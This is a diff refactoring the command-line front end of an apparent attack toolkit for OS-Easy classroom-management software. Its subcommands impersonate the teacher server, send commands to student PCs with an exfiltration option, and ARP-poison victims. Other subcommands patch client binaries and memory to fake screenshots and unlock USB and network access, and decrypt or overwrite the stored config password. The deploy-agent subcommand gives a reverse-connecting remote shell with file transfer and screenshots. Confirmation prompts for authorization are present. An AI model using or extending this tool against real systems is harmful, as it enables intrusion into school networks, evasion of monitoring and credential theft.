@@ -9,72 +9,148 @@ import sys
 
 
 def _log(text, tag="info"):
-    print(text)
+    """统一日志出口：tag 为 err/warn 时写 stderr，其余写 stdout。
+
+    GUI 侧有自己的日志面板，这里只服务 CLI；保留 tag 形参是为了调用点统一。
+    """
+    if tag in ("err", "warn"):
+        print(text, file=sys.stderr)
+    else:
+        print(text)
 
 
+def _read_bytes(path):
+    with open(path, "rb") as fh:
+        return fh.read()
+
+
+def _write_bytes(path, data):
+    with open(path, "wb") as fh:
+        fh.write(data)
+
+
+def _parse_fields(items):
+    """把 --field name=value 列表转成 dict，非法写法直接报错而不是静默丢弃。"""
+    values = {}
+    for item in items or []:
+        if "=" not in item:
+            raise ValueError("--field 需要 name=value 形式，得到 %r" % item)
+        name, _, value = item.partition("=")
+        name = name.strip()
+        if not name:
+            raise ValueError("--field 的字段名不能为空：%r" % item)
+        values[name] = value
+    return values
+
+
+def _targets_of(args, net):
+    targets = net.parse_targets(args.targets) if args.targets else [args.host]
+    if not targets:
+        _log("没有有效目标", "err")
+    return targets
+
+
+def _send_to_targets(send_one, targets, obj, port, timeout, want_reply, label):
+    """批量发送同一报文并打印结果；mmpc 与 liss 共用（原先两处逐行重复）。"""
+    sent = failed = replies = 0
+    for idx, host in enumerate(targets, 1):
+        prefix = "[%d/%d] " % (idx, len(targets)) if len(targets) > 1 else ""
+        res = send_one(host, port, obj, timeout=timeout, want_reply=want_reply)
+        if res["error"]:
+            failed += 1
+            _log("%s%s 失败: %s" % (prefix, host, res["error"]), "err")
+            continue
+        sent += 1
+        _log("%s%s → %s (%d B)" % (prefix, host, label, res["bytes"]))
+        for rep in res["replies"]:
+            source = rep.get("from")
+            replies += 1
+            _log("    <- %s %r" % (source, rep["text"]) if source
+                 else "    <- %r" % rep["text"])
+        if want_reply and not res["replies"]:
+            _log("    <- 无回包（超时）", "warn")
+    if len(targets) > 1:
+        _log("汇总: %d 个目标，成功 %d，失败 %d，回包 %d"
+             % (len(targets), sent, failed, replies))
+    return 0 if sent else 1
+
+
+# ---------------------------------------------------------------------------
+# 子命令
+# ---------------------------------------------------------------------------
 def cmd_selftest(_args):
     from .gui import app as gui_app
     return gui_app.selftest()
 
 
 def cmd_teacher(args):
+    from .core.protocol import frame_line
     from .services import teacher as T
+
+    def on_frame(direction, cmd, f1, f2, f3, payload, note=""):
+        _log(frame_line(">>" if direction == "out" else "<<", cmd, f1, f2, f3, payload))
+
     opts = T.TeacherOptions(
         listen=args.listen, handshake=args.handshake, teacher_ip=args.teacher_ip,
         student_ip=args.student_ip, student_name=args.student_name,
         controller_port=args.controller_port, policy=args.policy,
         script=args.script, replay=args.replay, heartbeat=args.heartbeat,
         duration=args.duration, once=args.once,
-        broadcast_channel=args.broadcast_channel, broadcast_interval=args.broadcast_interval)
-    srv = T.TeacherServer(opts, on_log=_log,
-                          on_frame=lambda d, cmd, f1, f2, f3, p, note="":
-                          _log(__import__("oseasy_toolkit.core.protocol", fromlist=["x"]).frame_line(">>" if d == "out" else "<<", cmd, f1, f2, f3, p)))
+        broadcast_channel=args.broadcast_channel,
+        broadcast_interval=args.broadcast_interval)
+    srv = T.TeacherServer(opts, on_log=_log, on_frame=on_frame)
     srv.start()
     try:
         while srv.running:
-            __import__("time").sleep(0.5)
+            # 用 stop_evt 等待而不是 sleep 轮询：可被 Ctrl-C 与 stop() 立即唤醒
+            srv.stop_evt.wait(0.5)
     except KeyboardInterrupt:
+        pass
+    finally:
         srv.stop()
     return 0
 
 
 def cmd_student(args):
-    import time
+    from .core.protocol import frame_line
     from .services import student as S
+
+    def on_frame(direction, cmd, f1, f2, f3, payload, note=""):
+        _log(frame_line("<<", cmd, f1, f2, f3, payload))
+
     opts = S.StudentOptions(server=args.server, ip=args.ip, user=args.user,
                             pc=args.pc, mac=args.mac, seat=args.seat,
                             heartbeat=args.heartbeat, jpeg_path=args.jpeg,
                             allow_exec=args.exec, exec_timeout=args.exec_timeout)
-    cli = S.StudentClient(opts, on_log=_log,
-                          on_frame=lambda d, c, f1, f2, f3, p, note="":
-                          _log(__import__("oseasy_toolkit.core.protocol", fromlist=["x"]).frame_line("<<", c, f1, f2, f3, p)))
-    cli.start()
+    client = S.StudentClient(opts, on_log=_log, on_frame=on_frame)
+    client.start()
     try:
+        import time
         time.sleep(args.timeout)
     finally:
-        cli.stop()
+        client.stop()
     return 0
 
 
 def cmd_zero(args):
-    import time
     from .services import zero_file as Z
+
     opts = Z.ZeroFileOptions(listen=args.listen, teacher_ip=args.teacher_ip,
                              exfil=args.exfil, http_bind=args.http_bind,
                              http_url=args.http_url, smb_share=args.smb_share,
-                             policy=args.policy)
+                             policy=args.policy, wait=args.wait, linger=args.linger)
     op = Z.ZeroFileOperator(opts, on_log=_log).start()
     try:
         if not op.server.clients:
             _log("等待学生连接 %ss …" % args.wait)
-            end = time.time() + args.wait
-            while time.time() < end and not op.server.clients:
-                time.sleep(0.3)
+            op.wait_for_student(args.wait)
         if op.server.clients:
             op.send_commands(args.cmd)
         else:
             _log("没有学生连接", "err")
-        time.sleep(max(0.0, args.linger))
+        if args.linger > 0:
+            import time
+            time.sleep(args.linger)
     finally:
         op.stop()
     return 0
@@ -84,136 +160,109 @@ def cmd_mmpc(args):
     from .catalog import mmpc9030 as M
     from .core import net as NET
     from .services import mmpc9030 as S
+
     if args.list_presets:
         _log("key                风险   步骤  名称")
-        for p in M.PRESETS:
-            _log("%-18s %-5s %-5d %s" % (p["key"], p["risk"], len(p["steps"]), p["name"]))
+        for preset in M.PRESETS:
+            _log("%-18s %-5s %-5d %s" % (preset["key"], preset["risk"],
+                                         len(preset["steps"]), preset["name"]))
         return 0
+
+    targets = _targets_of(args, NET)
+    if not targets:
+        return 2
+
     if args.preset:
         preset = M.preset(args.preset)
         if preset is None:
-            _log("未知预设: %s（可用: %s）" % (
-                args.preset, ", ".join(p["key"] for p in M.PRESETS)))
+            _log("未知预设: %s（可用: %s）"
+                 % (args.preset, ", ".join(p["key"] for p in M.PRESETS)), "err")
             return 2
         if preset["risk"] in ("高", "极高") and not args.yes:
-            print("预设「%s」风险为 %s，需加 --yes 确认已获授权。"
-                  % (preset["name"], preset["risk"]), file=sys.stderr)
+            _log("预设「%s」风险为 %s，需加 --yes 确认已获授权。"
+                 % (preset["name"], preset["risk"]), "err")
             return 2
-        targets = NET.parse_targets(args.targets) if args.targets else [args.host]
-        if not targets:
-            _log("没有有效目标")
-            return 2
-        _log("预设「%s」→ %d 个目标，%d 个步骤" % (
-            preset["name"], len(targets), len(preset["steps"])))
-        total_fail = 0
-        workers = max(1, int(getattr(args, "workers", 16) or 16))
-        _log("并发 %d（同一目标内步骤仍严格按序）" % workers)
+        workers = max(1, int(args.workers or 16))
+        _log("预设「%s」→ %d 个目标，%d 个步骤，并发 %d（同一目标内步骤仍严格按序）"
+             % (preset["name"], len(targets), len(preset["steps"]), workers))
         try:
             out = S.run_preset_many(preset, targets, port=args.port,
                                     timeout=args.timeout, workers=workers)
-        except Exception as exc:
-            _log("执行失败: %s" % exc)
+        except Exception as exc:                                  # noqa: BLE001
+            _log("执行失败: %s" % exc, "err")
             return 1
+        total_fail = 0
         for host, rows in out:
             _log("[%s]" % host)
             for step, res in rows:
                 if res["error"]:
                     total_fail += 1
-                    _log("  %-18s 失败: %s" % (step["type"], res["error"]))
+                    _log("  %-18s 失败: %s" % (step["type"], res["error"]), "err")
                     continue
                 _log("  %-18s 已发送 (%d B)" % (step["type"], res["bytes"]))
                 for rep in res["replies"]:
                     _log("      <- %r" % rep["text"])
         return 0 if not total_fail else 1
+
     if not args.type:
-        _log("需要 --type，或使用 --preset / --list-presets")
+        _log("需要 --type，或使用 --preset / --list-presets", "err")
         return 2
     cmd = M.get(args.type)
     if cmd is None:
-        _log("未知命令: %s" % args.type)
+        _log("未知命令: %s" % args.type, "err")
         return 2
-    values = {}
-    if args.json:
-        values = json.loads(args.json)
-    elif args.field:
-        for item in args.field:
-            k, _, v = item.partition("=")
-            values[k] = v
-    obj = S.build_payload(cmd, values)
-    ok, size, msg = S.check_payload(obj)
+    try:
+        values = json.loads(args.json) if args.json else _parse_fields(args.field)
+    except ValueError as exc:
+        _log("参数解析失败: %s" % exc, "err")
+        return 2
+    try:
+        obj = S.build_payload(cmd, values)
+    except ValueError as exc:
+        _log("字段不合法: %s" % exc, "err")
+        return 2
+    ok, _size, msg = S.check_payload(obj)
     _log(S.serialize(obj))
     if not ok:
-        _log(msg)
+        _log(msg, "err")
         return 2
-    targets = NET.parse_targets(args.targets) if args.targets else [args.host]
-    if not targets:
-        _log("没有有效目标")
-        return 2
-    sent = failed = replies = 0
-    for idx, host in enumerate(targets, 1):
-        prefix = "[%d/%d] " % (idx, len(targets)) if len(targets) > 1 else ""
-        res = S.send_one(host, args.port, obj, timeout=args.timeout,
-                         want_reply=bool(args.reply))
-        if res["error"]:
-            failed += 1
-            _log("%s%s 失败: %s" % (prefix, host, res["error"]))
-            continue
-        sent += 1
-        _log("%s%s → %s (%d B)" % (prefix, host, cmd["type"], res["bytes"]))
-        for rep in res["replies"]:
-            replies += 1
-            _log("    <- %s %r" % (rep["from"], rep["text"]))
-        if args.reply and not res["replies"]:
-            _log("    <- 无回包（超时）")
-    if len(targets) > 1:
-        _log("汇总: %d 个目标，成功 %d，失败 %d，回包 %d"
-             % (len(targets), sent, failed, replies))
-    return 0 if sent else 1
+    return _send_to_targets(S.send_one, targets, obj, args.port, args.timeout,
+                            bool(args.reply), cmd["type"])
 
 
 def cmd_regress(args):
     from .services import mmpc_regress
-    return mmpc_regress.run_regress(args.outdir)
+    return mmpc_regress.run_regress(args.outdir, on_log=_log)
 
 
 def cmd_liss(args):
     from .catalog import lisshelper8045 as L
     from .core import net as NET
     from .services import lisshelper as LS
+
     if args.probe:
         if args.targets:
-            _log("探针按单个目标运行，--targets 已忽略（当前 --host=%s）" % args.host)
-        return 0 if LS.probe(args.outdir, host=args.host)["status"] in ("PASS", "BLOCKED") else 1
+            _log("探针按单个目标运行，--targets 已忽略（当前 --host=%s）" % args.host, "warn")
+        summary = LS.probe(args.outdir, host=args.host, on_log=_log)
+        status = summary.get("status") if isinstance(summary, dict) else str(summary)
+        _log("探针状态: %s（详见 %s/summary.md）" % (status, args.outdir))
+        return 0 if status in ("PASS", "BLOCKED") else 1
+
     cmd = L.get(args.type)
     if cmd is None:
-        _log("未知命令: %s" % args.type)
+        _log("未知命令: %s" % args.type, "err")
         return 2
-    values = json.loads(args.json) if args.json else {}
+    try:
+        values = json.loads(args.json) if args.json else {}
+    except ValueError as exc:
+        _log("--json 解析失败: %s" % exc, "err")
+        return 2
     obj = LS.build_payload(cmd, values)
-    targets = NET.parse_targets(args.targets) if args.targets else [args.host]
+    targets = _targets_of(args, NET)
     if not targets:
-        _log("没有有效目标")
         return 2
-    sent = failed = replies = 0
-    for idx, host in enumerate(targets, 1):
-        prefix = "[%d/%d] " % (idx, len(targets)) if len(targets) > 1 else ""
-        res = LS.send_one(host, args.port, obj, timeout=args.timeout,
-                          want_reply=bool(cmd.get("replies")))
-        if res["error"]:
-            failed += 1
-            _log("%s%s 失败: %s" % (prefix, host, res["error"]))
-            continue
-        sent += 1
-        _log("%s%s → %s (%d B)" % (prefix, host, cmd["type"], res["bytes"]))
-        for rep in res["replies"]:
-            replies += 1
-            _log("    <- %r" % rep["text"])
-        if cmd.get("replies") and not res["replies"]:
-            _log("    <- 无回包（超时）")
-    if len(targets) > 1:
-        _log("汇总: %d 个目标，成功 %d，失败 %d，回包 %d"
-             % (len(targets), sent, failed, replies))
-    return 0 if sent else 1
+    return _send_to_targets(LS.send_one, targets, obj, args.port, args.timeout,
+                            bool(cmd.get("replies")), cmd["type"])
 
 
 def cmd_arp(args):
@@ -222,8 +271,8 @@ def cmd_arp(args):
         return A.run_lab(out_path=args.out, keep=args.keep)
     if args.action == "poison":
         frame = A.poison(args.iface, args.victim, args.victim_mac, args.teacher_ip,
-                         interval=args.interval, count=args.count, dry_run=args.dry_run,
-                         on_log=_log)
+                         interval=args.interval, count=args.count,
+                         dry_run=args.dry_run, on_log=_log)
         if args.dry_run:
             _log(frame.hex())
         return 0
@@ -233,181 +282,269 @@ def cmd_arp(args):
         return 0
     return 2
 
+
 def cmd_scan(args):
     from .core import net as NET
     from .services import discovery as D
+
     if not args.yes:
         if sys.stdin.isatty():
             ans = input("将扫描本机所在网段（仅限已授权网络）。继续? [y/N] ")
             if ans.strip().lower() not in ("y", "yes"):
                 return 1
         else:
-            print("非交互运行需加 --yes 确认仅扫描已授权网段。", file=sys.stderr)
+            _log("非交互运行需加 --yes 确认仅扫描已授权网段。", "err")
             return 2
     try:
-        targets = D.scan_targets(cidr=args.cidr or None,
-                                 targets=NET.parse_targets(args.targets) if args.targets else None)
-    except Exception as exc:
-        print("目标错误: %s" % exc, file=sys.stderr)
+        targets = D.scan_targets(
+            cidr=args.cidr or None,
+            targets=NET.parse_targets(args.targets) if args.targets else None)
+    except Exception as exc:                                      # noqa: BLE001
+        _log("目标错误: %s" % exc, "err")
         return 2
     rows = D.scan(targets=targets, mode=args.mode, timeout=args.timeout,
                   workers=args.workers, mmpc_port=args.mmpc_port,
-                  liss_port=args.liss_port, teacher_port=args.teacher_port)
+                  liss_port=args.liss_port, teacher_port=args.teacher_port,
+                  on_error=lambda msg: _log("探测告警: %s" % msg, "warn"))
     if args.os_easy_only:
         rows = [r for r in rows if r["kind"] == "os-easy"]
     if args.json:
-        import json as _json
-        with open(args.json, "w", encoding="utf-8") as f:
-            _json.dump(rows, f, ensure_ascii=False, indent=1)
+        with open(args.json, "w", encoding="utf-8") as fh:
+            json.dump(rows, fh, ensure_ascii=False, indent=1)
     if args.print_hosts:
-        for r in rows:
-            print(r["ip"])
-        print("共 %d 台" % len(rows), file=sys.stderr)
+        for row in rows:
+            print(row["ip"])
+        _log("共 %d 台" % len(rows))
     else:
         print(D.format_table(rows))
     return 0
 
 
-def cmd_patch(args):
-    from .patch import broadcast, crypto, engine, memory, runtime_unlock, shellcode, tables, verify
-    d = args.dir
-    if args.verify or args.list:
-        rep = verify.report(d)
-        print(verify.format_report(rep) if args.verify else json.dumps(rep, ensure_ascii=False, indent=1))
-        return 0
-    apply_keys = None
+# ---------------------------------------------------------------------------
+# patch：每个操作一个函数（原先 141 行的 if 长链）
+# ---------------------------------------------------------------------------
+def _patch_tables():
+    from .patch import tables
+    sols = dict((s["key"], s) for s in tables.SOLUTIONS)
+    mems_key = dict((m["key"], m) for m in tables.MEM_PATCHES)
+    mems_num = dict((m["num"], m) for m in tables.MEM_PATCHES)
+    return tables, sols, mems_key, mems_num
+
+
+def _patch_list(d):
+    from .patch import verify
+    rep = verify.report(d)
+    _log("%-22s %-28s %s" % ("key", "state", "target"))
+    for row in rep["solutions"] + rep["extra"]:
+        _log("%-22s %-28s %s" % (row["key"], row.get("state", ""),
+                                 ",".join(row.get("files") or [])))
+    for row in rep["mem"]:
+        _log("%-22s %-28s %s" % (row["key"], "运行时补丁",
+                                 "%s@rva=0x%x" % (row["module"], row["rva"])))
+    mmpc = rep["mmpc"] or {}
+    if mmpc:
+        _log("%-22s %-28s %s" % ("mmpc_file", mmpc.get("state", ""),
+                                 ",".join(mmpc.get("files") or [])))
+    stat = verify.summary(rep)
+    _log("# 共 %d 项：可应用 %d / 已修改 %d / 缺失 %d / 异常 %d"
+         % (stat["total"], stat["apply"], stat["applied"], stat["missing"], stat["bad"]))
+    return 0
+
+
+def _patch_apply(args, d, tables, sols):
+    from .patch import engine, verify
     if args.apply:
-        apply_keys = [k.strip() for k in args.apply.split(",") if k.strip()]
-    elif args.apply_safe:
-        apply_keys = ([s["key"] for s in tables.SOLUTIONS]
-                      + [t["key"] for t in tables.EXTRA_TARGETS])
-    if apply_keys is not None:
-        if args.dry_run:
-            _log("dry-run：只报告将要改动的内容，不写文件")
-        for key in apply_keys:
-            sol = next((s for s in tables.SOLUTIONS if s["key"] == key), None)
-            if sol:
-                if args.dry_run:
-                    state, _tag = engine.solution_state_for_dir(d, sol)
-                    _log("%s: [dry] 当前 %s → %s" % (
-                        key, state, "将修改" if state == "未修改" else "跳过"))
-                    continue
-                ok, msg = engine.apply_solution(d, sol)
-                _log("%s: %s %s" % (key, "OK" if ok else "FAIL", msg))
+        keys = [k.strip() for k in args.apply.split(",") if k.strip()]
+    else:
+        keys = ([s["key"] for s in tables.SOLUTIONS]
+                + [t["key"] for t in tables.EXTRA_TARGETS])
+    if args.dry_run:
+        _log("dry-run：只报告将要改动的内容，不写文件")
+    failed = 0
+    for key in keys:
+        sol = sols.get(key)
+        if sol:
+            if args.dry_run:
+                state, _tag = engine.solution_state_for_dir(d, sol)
+                _log("%s: [dry] 当前 %s → %s"
+                     % (key, state, "将修改" if state == "未修改" else "跳过"))
                 continue
-            tgt = engine.target_for(key)
-            if tgt:
-                if args.dry_run:
-                    state, _tag = engine.target_state(d, tgt)
-                    _log("%s: [dry] 当前 %s" % (key, state))
-                    continue
-                _log("%s: %s" % (key, engine.apply_target(d, tgt, _log)))
+            ok, msg = engine.apply_solution(d, sol)
+            _log("%s: %s %s" % (key, "OK" if ok else "FAIL", msg), "info" if ok else "err")
+            failed += 0 if ok else 1
+            continue
+        tgt = engine.target_for(key)
+        if tgt:
+            if args.dry_run:
+                state, _tag = engine.target_state(d, tgt)
+                _log("%s: [dry] 当前 %s" % (key, state))
                 continue
-            if key == "mmpc_file":
-                if args.dry_run:
-                    _log("mmpc_file: [dry] 跳过（需先停 MMPC 服务）")
-                    continue
-                _log("mmpc_file: %s" % engine.mmpc_file_patch(d, _log))
+            ok = bool(engine.apply_target(d, tgt, _log))
+            _log("%s: %s" % (key, "OK" if ok else "FAIL"), "info" if ok else "err")
+            failed += 0 if ok else 1
+            continue
+        if key == "mmpc_file":
+            if args.dry_run:
+                _log("mmpc_file: [dry] 跳过（需先停 MMPC 服务）")
                 continue
-            _log("未知目标: %s" % key)
-        verify.invalidate(d)
+            ok = bool(engine.mmpc_file_patch(d, _log))
+            failed += 0 if ok else 1
+            continue
+        _log("未知目标: %s" % key, "err")
+        failed += 1
+    verify.invalidate(d)
+    return 0 if not failed else 1
+
+
+def _patch_restore(args, d, sols):
+    from .patch import engine, verify
+    failed = 0
+    for key in [k.strip() for k in args.restore.split(",") if k.strip()]:
+        sol = sols.get(key)
+        if sol:
+            ok, msg = engine.restore_solution(d, sol)
+            _log("%s: %s" % (key, msg), "info" if ok else "err")
+            failed += 0 if ok else 1
+            continue
+        tgt = engine.target_for(key)
+        if tgt:
+            ok = bool(engine.restore_target(d, tgt, _log))
+            failed += 0 if ok else 1
+            continue
+        if key == "mmpc_file":
+            failed += 0 if engine.mmpc_file_restore(d, _log) else 1
+            continue
+        _log("未知目标: %s" % key, "err")
+        failed += 1
+    # 还原后必须失效校验缓存，否则下一次 report 还是旧状态
+    verify.invalidate(d)
+    return 0 if not failed else 1
+
+
+def _patch_export(args, d):
+    from .patch import verify
+    rep = verify.report(d)
+    blob = json.dumps({"dir": d, "summary": verify.summary(rep), "report": rep},
+                      ensure_ascii=False, indent=1, default=str)
+    if args.export == "-":
+        print(blob)
+    else:
+        with open(args.export, "w", encoding="utf-8") as fh:
+            fh.write(blob)
+        _log("报告已导出 %s" % args.export)
+    return 0
+
+
+def _patch_backups(d):
+    from .patch import verify
+    rows = verify.backup_files(d)
+    for row in rows:
+        _log("%-34s %10s  %s" % (row["name"], row["size"],
+                                 "原文件存在" if row["original_exists"] else "原文件缺失"))
+    _log("# %d 个备份文件" % len(rows))
+    return 0
+
+
+def _patch_rollback(d):
+    from .patch import verify
+    rows = verify.backup_files(d)
+    if not rows:
+        _log("该目录没有备份文件（.bak）", "err")
+        return 1
+    ok_all = True
+    for row in rows:
+        ok, msg = verify.restore_backup(row["path"], row["original"])
+        _log(msg, "info" if ok else "err")
+        ok_all = ok_all and ok
+    verify.invalidate(d)
+    return 0 if ok_all else 1
+
+
+def _patch_mem(args, key, enable, mems_key, mems_num):
+    from .patch import memory
+    spec = mems_key.get(key) or mems_num.get(key)
+    if not spec:
+        _log("未知编号: %s（可用 key 或编号，如 maxconnect / ⑥）" % key, "err")
+        return 2
+    return 0 if memory.mem_patch_full(spec, _log, enable=enable) else 1
+
+
+def _patch_crypto(args):
+    from .patch import crypto
+    passphrase, src = crypto.passphrase(args.student_exe or None, args.conf)
+    if args.crypto_read:
+        _log("passphrase: %s" % src)
+        blob = bytes.fromhex(crypto.conf_field(_read_bytes(args.conf)))
+        _log("password: %r" % crypto.decrypt(blob, passphrase).decode("utf-8", "replace"))
         return 0
+    blob = crypto.encrypt(args.crypto_set.encode("utf-8"), passphrase)
+    sig = crypto.conf_write(args.conf, blob, resign=True)
+    _log("written, sig=%s" % sig)
+    return 0
+
+
+def _patch_broadcast(args):
+    from .patch import broadcast
+    src, dst = args.broadcast
+    data = bytearray(_read_bytes(src))
+    points = broadcast.SCHEMES[args.scheme]
+    errs = broadcast.verify_points(data, points)
+    if errs:
+        for item in errs:
+            _log(item, "err")
+        return 1
+    applied = broadcast.apply_points(data, points)
+    if args.dry_run:
+        _log("dry-run: %d points" % len(applied))
+        return 0
+    _write_bytes(dst, bytes(data))
+    _log("written %s (%d points)" % (dst, len(applied)))
+    return 0
+
+
+def cmd_patch(args):
+    from .patch import engine, runtime_unlock, shellcode, verify
+
+    d = args.dir
+    tables, sols, mems_key, mems_num = _patch_tables()
+
+    if args.verify:
+        print(verify.format_report(verify.report(d)))
+        return 0
+    if args.list:
+        return _patch_list(d)
+    if args.apply is not None or args.apply_safe:
+        return _patch_apply(args, d, tables, sols)
     if args.restore:
-        for key in args.restore.split(","):
-            sol = next((s for s in tables.SOLUTIONS if s["key"] == key), None)
-            if sol:
-                ok, msg = engine.restore_solution(d, sol)
-                _log("%s: %s" % (key, msg))
-                continue
-            tgt = engine.target_for(key)
-            if tgt:
-                engine.restore_target(d, tgt, _log)
-                continue
-            if key == "mmpc_file":
-                engine.mmpc_file_restore(d, _log)
-                continue
-            _log("未知目标: %s" % key)
-        return 0
+        return _patch_restore(args, d, sols)
     if args.export:
-        rep = verify.report(d)
-        blob = json.dumps({"dir": d, "summary": verify.summary(rep), "report": rep},
-                          ensure_ascii=False, indent=1, default=str)
-        if args.export == "-":
-            print(blob)
-        else:
-            with open(args.export, "w", encoding="utf-8") as fh:
-                fh.write(blob)
-            _log("报告已导出 %s" % args.export)
-        return 0
+        return _patch_export(args, d)
     if args.backups:
-        rows = verify.backup_files(d)
-        for row in rows:
-            _log("%-34s %10s  %s" % (row["name"], row["size"],
-                                     "原文件存在" if row["original_exists"] else "原文件缺失"))
-        _log("# %d 个备份文件" % len(rows))
-        return 0
+        return _patch_backups(d)
     if args.rollback_all:
-        rows = verify.backup_files(d)
-        if not rows:
-            _log("该目录没有备份文件（.bak）")
-            return 1
-        ok_all = True
-        for row in rows:
-            ok, msg = verify.restore_backup(row["path"], row["original"])
-            _log(msg)
-            ok_all = ok_all and ok
-        verify.invalidate(d)
-        return 0 if ok_all else 1
-    if args.mmpc_file:
-        return 0 if engine.mmpc_file_patch(d, _log) else 1
+        return _patch_rollback(d)
     if args.mem:
-        spec = next((s for s in tables.MEM_PATCHES if s["num"] == args.mem), None)
-        if not spec:
-            _log("未知编号: %s" % args.mem)
-            return 2
-        return 0 if memory.mem_patch_full(spec, _log, enable=True) else 1
+        return _patch_mem(args, args.mem, True, mems_key, mems_num)
     if args.mem_restore:
-        spec = next((s for s in tables.MEM_PATCHES if s["num"] == args.mem_restore), None)
-        if not spec:
-            _log("未知编号: %s" % args.mem_restore)
-            return 2
-        return 0 if memory.mem_patch_full(spec, _log, enable=False) else 1
+        return _patch_mem(args, args.mem_restore, False, mems_key, mems_num)
+    if args.mmpc_file:
+        ok = bool(engine.mmpc_file_patch(d, _log))
+        verify.invalidate(d)
+        return 0 if ok else 1
     if args.fake_screen:
         tgt = engine.target_for("screencap_fake")
-        return 0 if shellcode.apply_fake_screen(d, tgt, args.fake_screen, _log) else 1
+        ok = shellcode.apply_fake_screen(d, tgt, args.fake_screen, _log,
+                                         allow_unverified=args.allow_unverified)
+        return 0 if ok else 1
     if args.usb_unlock:
         return 0 if runtime_unlock.usb_unlock_full(_log) else 1
     if args.net_unlock:
         return 0 if runtime_unlock.net_enable_full(_log) else 1
-    if args.crypto_read:
-        pp, src = crypto.passphrase(args.student_exe or None, args.conf)
-        _log("passphrase: %s" % src)
-        blob = bytes.fromhex(crypto.conf_field(open(args.conf, "rb").read()))
-        _log("password: %r" % crypto.decrypt(blob, pp).decode("utf-8", "replace"))
-        return 0
-    if args.crypto_set:
-        pp, _src = crypto.passphrase(args.student_exe or None, args.conf)
-        blob = crypto.encrypt(args.crypto_set.encode("utf-8"), pp)
-        sig = crypto.conf_write(args.conf, blob, resign=True)
-        _log("written, sig=%s" % sig)
-        return 0
+    if args.crypto_read or args.crypto_set:
+        return _patch_crypto(args)
     if args.broadcast:
-        src, dst = args.broadcast
-        data = bytearray(open(src, "rb").read())
-        points = broadcast.SCHEMES[args.scheme]
-        errs = broadcast.verify_points(data, points)
-        if errs:
-            for e in errs:
-                _log(e)
-            return 1
-        applied = broadcast.apply_points(data, points)
-        if args.dry_run:
-            _log("dry-run: %d points" % len(applied))
-            return 0
-        open(dst, "wb").write(bytes(data))
-        _log("written %s (%d points)" % (dst, len(applied)))
-        return 0
-    _log("没有指定操作，使用 --list/--verify 先看状态")
+        return _patch_broadcast(args)
+    _log("没有指定操作，使用 --list / --verify 先看状态")
     return 0
 
 
@@ -423,24 +560,23 @@ def cmd_agent(args):
     from .services import mmpc9030 as S
 
     if not args.yes:
-        _log("投放 Agent 属高风险动作：确认目标已获授权后加 --yes 再执行")
+        _log("投放 Agent 属高风险动作：确认目标已获授权后加 --yes 再执行", "err")
         return 2
     host = (args.host or "").strip()
     if not host:
-        _log("缺少 --host")
+        _log("缺少 --host", "err")
         return 2
     ip = args.local_ip or local_ip()
     auto = not args.no_auto_port
     sess = A.AgentSession(bind=args.bind,
                           http_port=0 if auto else args.http_port,
-                          exfil_port=0 if auto else args.exfil_port,
                           rev_port=0 if auto else args.rev_port,
                           accept_timeout=args.wait, on_log=_log,
                           mode=args.mode, interp=args.interp)
     try:
         ports = sess.start(ip)
-        _log("本机 %s；端口 脚本 %d / 回传 %d / 反连 %d；模式 %s"
-             % (ip, ports["http"], ports["exfil"], ports["rev"], args.mode))
+        _log("本机 %s；端口 脚本 %d / 反连 %d；模式 %s"
+             % (ip, ports["http"], ports["rev"], args.mode))
         cmd3 = sess.cmd3(ip)
         _log("启动命令: %s" % cmd3)
         res = S.deploy_agent_cmd3(host, cmd3)
@@ -450,7 +586,7 @@ def cmd_agent(args):
             return 1
         _log("等待 Agent 反连 %s:%d（最多 %ss）…" % (ip, ports["rev"], args.wait))
         if not sess.wait(args.wait):
-            _log("等待失败: %s" % (sess.error or "未知原因"))
+            _log("等待失败: %s" % (sess.error or "未知原因"), "err")
             return 1
         agent = sess.agent
         _log("已连接: %s" % (agent.greeting or ""))
@@ -461,14 +597,14 @@ def cmd_agent(args):
             print(agent.exec_cmd(cmd).rstrip())
         if args.ls:
             for entry in agent.ls(args.ls):
-                _log("  %-40s %10s  %s" % (entry["name"],
-                                           "-" if entry["dir"] else S.natural_size(entry["size"]),
-                                           S.ticks_to_str(entry["ticks"])))
+                _log("  %-40s %10s  %s"
+                     % (entry["name"],
+                        "-" if entry["dir"] else S.natural_size(entry["size"]),
+                        S.ticks_to_str(entry["ticks"])))
         if args.get:
             remote, local = args.get
             local = local or os.path.basename(remote.replace("\\", "/"))
-            n = agent.download(remote, local,
-                               progress=lambda d, t: None)
+            n = agent.download(remote, local)
             _log("下载 %s → %s (%s)" % (remote, local, S.natural_size(n)))
         if args.put:
             local, remote = args.put
@@ -477,12 +613,24 @@ def cmd_agent(args):
             _log("上传 %s → %s (%s)" % (local, remote, S.natural_size(n)))
         if args.shot:
             data = agent.shot()
-            with open(args.shot, "wb") as fh:
-                fh.write(data)
+            _write_bytes(args.shot, data)
             _log("截图 %s (%s)" % (args.shot, S.natural_size(len(data))))
         return 0
     finally:
         sess.stop()
+
+
+# ---------------------------------------------------------------------------
+# 参数
+# ---------------------------------------------------------------------------
+def _add_target_args(parser, default_port, default_timeout):
+    """mmpc 与 liss 共用的目标参数（原先两处重复声明）。"""
+    parser.add_argument("--host", default="127.0.0.1")
+    parser.add_argument("--targets", default="",
+                        help="批量目标：逗号/分号/空格分隔，支持 10.0.0.5-20 或 10.0.0.5-10.0.0.9")
+    parser.add_argument("--port", type=int, default=default_port)
+    parser.add_argument("--json", default=None, help="字段 JSON，如 '{\"teaIp\":\"10.0.0.1\"}'")
+    parser.add_argument("--timeout", type=float, default=default_timeout)
 
 
 def build_parser():
@@ -490,15 +638,18 @@ def build_parser():
     sub = p.add_subparsers(dest="cmd", required=True)
 
     sub.add_parser("selftest").set_defaults(func=cmd_selftest)
-    sub.add_parser("gui").set_defaults(func=lambda a: __import__("oseasy_toolkit.gui.app", fromlist=["main"]).main([]))
+    sub.add_parser("gui").set_defaults(func=_cmd_gui)
 
     t = sub.add_parser("teacher")
     t.add_argument("--listen", default="0.0.0.0:9003")
     t.add_argument("--handshake", action="store_true")
-    t.add_argument("--teacher-ip"); t.add_argument("--student-ip"); t.add_argument("--student-name")
+    t.add_argument("--teacher-ip")
+    t.add_argument("--student-ip")
+    t.add_argument("--student-name")
     t.add_argument("--controller-port", type=int, default=8040)
     t.add_argument("--policy", default="none", choices=["none", "clear", "default"])
-    t.add_argument("--script"); t.add_argument("--replay")
+    t.add_argument("--script")
+    t.add_argument("--replay")
     t.add_argument("--heartbeat", type=float, default=5.0)
     t.add_argument("--duration", type=float, default=0)
     t.add_argument("--once", action="store_true")
